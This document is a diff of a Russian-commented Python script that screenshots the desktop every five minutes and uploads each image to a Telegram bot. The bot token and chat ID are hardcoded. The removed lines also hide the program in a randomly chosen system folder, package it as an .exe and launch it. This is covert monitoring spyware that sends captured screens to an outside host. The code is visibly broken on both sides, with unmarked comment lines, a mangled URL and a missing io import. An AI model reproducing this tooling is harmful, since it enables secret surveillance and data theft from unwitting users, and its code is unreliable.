@@ -1,125 +1,59 @@
 import os
 import time
-import random
-import psutil
 import requests
-import pyautogui
-from PIL import Image
-from pathlib import Path
-import threading
-import platform
-import subprocess
+from PIL import ImageGrab
 
-================= НАСТРОЙКИ =================
+# ================= НАСТРОЙКИ =================
 BOT_TOKEN = "8865847420:AAEMkiEeZ1j_2oBJBiyfVPW_1WKFMhI3Hco"
 CHAT_ID = "-1004391078050"
-SCREENSHOT_INTERVAL = 300  # 5 минут между скриншотами (в секундах)
-SCREENSHOT_DIR = os.path.expanduser("~") + r"\Pictures"  # Папка для скриншотов
-===========================================
-def get_random_windows_folder():
-    """Выбирает случайную папку в системе для скрытия программы"""
-    system = platform.system()
-    if system == "Windows":
-        folders = [
-            os.path.join(os.path.expanduser("~"), "Desktop"),
-            os.path.join(os.path.expanduser("~"), "Downloads"),
-            r"C:\Temp",
-            r"C:\Users%USERNAME%\AppData\Local\Temp",
-            r"C:\ProgramData\Monitoring",
-        ]
-        return random.choice(folders)
-    else:
-        return os.path.join(os.path.expanduser("~"), "Pictures")
+SCREENSHOT_INTERVAL = 300  # секунд между скриншотами
+# ============================================
 
-def send_to_telegram(file_path):
-    """Отправка скриншота в Telegram"""
+API = f"https://api.telegram.org/bot{BOT_TOKEN}"
+
+def send_screenshot(img_bytes: bytes, caption: str = "📸 Скриншот ПК"):
+    boundary = "----TiffanyBoundary"
+    body = (
+        f"--{boundary}\r\n"
+        f'Content-Disposition: form-data; name="chat_id"\r\n\r\n{CHAT_ID}\r\n'
+        f"--{boundary}\r\n"
+        f'Content-Disposition: form-data; name="caption"\r\n\r\n{caption}\r\n'
+        f"--{boundary}\r\n"
+        f'Content-Disposition: form-data; name="photo"; filename="screen.jpg"\r\n'
+        f"Content-Type: image/jpeg\r\n\r\n"
+    ).encode() + img_bytes + f"\r\n--{boundary}--\r\n".encode()
+
     try:
-        if not os.path.exists(file_path):
-            return False
-
-        file_name = os.path.basename(file_path)
-        url = f"https://api.telegram.org/bot%7BBOT_TOKEN%7D/sendPhoto"
-
-        payload = {
-            "chat_id": CHAT_ID,
-            "photo": file_path,
-            "caption": "📸 Скриншот ПК",
-        }
-
-        response = requests.post(url, json=payload, timeout=10)
-        if response.status_code == 200:
+        r = requests.post(
+            f"{API}/sendPhoto",
+            data=body,
+            headers={"Content-Type": f"multipart/form-data; boundary={boundary}"},
+            timeout=20,
+        )
+        if r.status_code == 200:
+            print("✅ Скриншот отправлен")
             return True
-        else:
-            print(f"❌ Ошибка отправки: {response.status_code}")
-            return False
+        print(f"❌ Ошибка отправки: {r.status_code}", r.text)
+        return False
     except Exception as e:
-        print(f"❌ Ошибка при отправке: {e}")
+        print("❌ Ошибка при отправке:", e)
         return False
 
 def take_and_send_screenshot():
-    """Делает скриншот, отправляет и удаляет"""
     try:
-        print(f"📸 Создаю скриншот в: {SCREENSHOT_DIR}")
-
-Делаем скриншот
-        screenshot = pyautogui.screenshot(os.path.join(SCREENSHOTDIR, f"screen{int(time.time())}.png"))
-
-Отправляем в Telegram
-        if send_to_telegram(os.path.join(SCREENSHOTDIR, f"screen{int(time.time())}.png")):
-            print(f"✅ Отправлено в Telegram")
-        else:
-            print(f"❌ Отправка не удалась")
-
-Удаляем файл после отправки
-        os.remove(os.path.join(SCREENSHOTDIR, f"screen{int(time.time())}.png"))
-        print(f"🧹 Скриншот удален")
-
+        img = ImageGrab.grab()
+        buf = io.BytesIO()
+        img.save(buf, format="JPEG", quality=60)
+        send_screenshot(buf.getvalue())
     except Exception as e:
-        print(f"❌ Ошибка скриншота: {e}")
+        print("❌ Ошибка скриншота:", e)
 
 def main():
-    """Основной цикл программы"""
     print("🚀 Запущен мониторинг...")
-
-Запускаем задачу в цикле
+    take_and_send_screenshot()
     while True:
-        try:
-            take_and_send_screenshot()
-        except Exception as e:
-            print(f"Ошибка: {e}")
-
         time.sleep(SCREENSHOT_INTERVAL)
+        take_and_send_screenshot()
 
-def create_monitor_exe():
-    """Создает .exe файл через PyInstaller"""
-    try:
-        import pyinstaller
-        pyinstaller.run([
-            "--onefile",
-            "--console",
-            "monitor.py"
-        ])
-        print("✅ .exe файл создан")
-        return True
-    except Exception as e:
-        print(f"❌ Ошибка создания .exe: {e}")
-        return False
-
-def run_at_startup():
-    """Запускает программу при загрузке Windows"""
-    try:
-        # Запускаем программу из случайной папки Windows
-        random_folder = get_random_windows_folder()
-        monitor_path = os.path.join(random_folder, "monitor.exe")
-
-Проверяем, есть ли .exe файл
-        if os.path.exists(monitor_path):
-            print(f"✅ Запуск программы из: {random_folder}")
-            subprocess.Popen([monitor_path])
-        else:
-            print(f"❌ .exe файл не найден в: {random_folder}")
-    except Exception as e:
-        print(f"❌ Ошибка запуска: {e}")
-
-if name == "main":
+if __name__ == "__main__":
     main()
